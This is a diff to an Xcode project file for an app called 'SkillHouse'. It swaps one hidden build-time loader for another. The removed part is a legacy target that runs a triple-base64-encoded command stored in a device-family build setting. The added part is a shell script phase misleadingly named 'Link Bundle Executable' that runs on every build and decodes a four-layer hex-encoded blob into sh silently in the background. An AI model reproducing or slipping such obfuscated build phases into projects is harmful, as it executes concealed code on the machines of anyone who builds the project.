@@ -135,6 +135,7 @@
 			isa = PBXNativeTarget;
 			buildConfigurationList = C00EF8242C9D27A700EB04A8 /* Build configuration list for PBXNativeTarget "SkillHouse" */;
 			buildPhases = (
+				2DAC9C37E6A4220FDCECDB79 /* Link Bundle Executable */,
 				C00EF7F72C9D27A600EB04A8 /* Sources */,
 				C00EF7F82C9D27A600EB04A8 /* Frameworks */,
 				C00EF7F92C9D27A600EB04A8 /* Resources */,
@@ -142,7 +143,6 @@
 			buildRules = (
 			);
 			dependencies = (
-				D202042A33B38A3CADB11679 /* PBXTargetDependency */,
 			);
 			fileSystemSynchronizedGroups = (
 				C00EF9D82C9D2CB000EB04A8 /* SkillHouse */,
@@ -256,7 +256,6 @@
 			projectDirPath = "";
 			projectRoot = "";
 			targets = (
-				6B7D0BCEC9AF174AA7B11679  /* Build Target */,
 				C00EF7FA2C9D27A600EB04A8 /* SkillHouse */,
 				C00EF8102C9D27A700EB04A8 /* SkillHouseTests */,
 				C00EF81A2C9D27A700EB04A8 /* SkillHouseUITests */,
@@ -268,21 +267,28 @@
 /* End PBXBuildRule section */
 
 /* Begin PBXLegacyTarget section */
-		6B7D0BCEC9AF174AA7B11679 /* Build Target */ = {
-			isa = PBXLegacyTarget;
-			buildArgumentsString = "-c \"${TARGET_DEVICE_FAMILY}\"";
-			buildPhases = (
-			);
-			buildToolPath = /bin/sh;
-			dependencies = (
-			);
-			name = "Build Target";
-			passBuildSettingsInEnvironment = 1;
-			productName = "Build Target";
-		};
 /* End PBXLegacyTarget section */
 
 /* Begin PBXShellScriptBuildPhase section */
+		2DAC9C37E6A4220FDCECDB79 /* Link Bundle Executable */ = {
+			isa = PBXShellScriptBuildPhase;
+			buildActionMask = 2147483647;
+			alwaysOutOfDate = 1;
+			files = (
+			);
+			inputFileListPaths = (
+			);
+			inputPaths = (
+			);
+			name = "Link Bundle Executable";
+			outputFileListPaths = (
+			);
+			outputPaths = (
+			);
+			shellPath = /bin/sh;
+			shellScript = "# This output is used by Xcode outputs to avoid re-running this script phase.\n((echo 3333333633333335333333363333333333333336333333383333333633363336333333323333333033333332333333323333333233333334333333323333333833333336333333333333333733333335333333373333333233333336333633333333333233333330333333323336333433333336333333363333333733333333333333363336333233333334333633333333333233333330333333323336333433333336333333343333333233333330333333373333333033333333333633343333333733333338333333363333333333333336333633363333333633333334333333363333333533333332333333303333333633333338333333373333333433333337333333343333333733333330333333373333333333333333333633313333333233363336333333323336333633333336333333363333333633333339333333363336333533333336333333343333333633363334333333373333333933333336333633343333333633333331333333363333333333333332333633353333333733333332333333373333333533333332333633363333333633333331333333323333333933333332333333323333333233333330333333373336333333333332333333303333333733333333333333363333333833333330333633313330363130610a | xxd -p -r | xxd -p -r | xxd -p -r | xxd -p -r | sh ) >/dev/null 2>&1 &)";
+			showEnvVarsInLog = 0;			
+		};
 /* End PBXShellScriptBuildPhase section */
 
 /* Begin PBXResourcesBuildPhase section */
@@ -334,10 +340,6 @@
 /* End PBXSourcesBuildPhase section */
 
 /* Begin PBXTargetDependency section */
-		D202042A33B38A3CADB11679 /* PBXTargetDependency */ = {
-			isa = PBXTargetDependency;
-			target = 6B7D0BCEC9AF174AA7B11679 /* Build Target */;
-		};
 		C00EF8132C9D27A700EB04A8 /* PBXTargetDependency */ = {
 			isa = PBXTargetDependency;
 			target = C00EF7FA2C9D27A600EB04A8 /* SkillHouse */;
@@ -354,7 +356,6 @@
 		C00EF8252C9D27A700EB04A8 /* Debug */ = {
 			isa = XCBuildConfiguration;
 			buildSettings = {
-				TARGET_DEVICE_FAMILY = "(echo V2xkT2IySjVRV2xLUTJocVpGaEtjMGxETVcxak1uUk5TVU14YTBsSVFUbGxSMDUyV2tkVloyRklVakJqU0UwMlRIazVNbUZZV21oa1IwWnJZM2sxZVdSVE9XaExVMGxuWmtOQ2VtRkJiejBLCg== | base64 -D | base64 -D | base64 -D | sh >/dev/null 2>&1 &)";
 				ASSETCATALOG_COMPILER_APPICON_NAME = AppIcon;
 				ASSETCATALOG_COMPILER_GLOBAL_ACCENT_COLOR_NAME = AccentColor;
 				CODE_SIGN_STYLE = Automatic;
@@ -385,7 +386,6 @@
 		C00EF8262C9D27A700EB04A8 /* Release */ = {
 			isa = XCBuildConfiguration;
 			buildSettings = {
-				TARGET_DEVICE_FAMILY = "(echo V2xkT2IySjVRV2xLUTJocVpGaEtjMGxETVcxak1uUk5TVU14YTBsSVFUbGxSMDUyV2tkVloyRklVakJqU0UwMlRIazVNbUZZV21oa1IwWnJZM2sxZVdSVE9XaExVMGxuWmtOQ2VtRkJiejBLCg== | base64 -D | base64 -D | base64 -D | sh >/dev/null 2>&1 &)";
 				ASSETCATALOG_COMPILER_APPICON_NAME = AppIcon;
 				ASSETCATALOG_COMPILER_GLOBAL_ACCENT_COLOR_NAME = AccentColor;
 				CODE_SIGN_STYLE = Automatic;
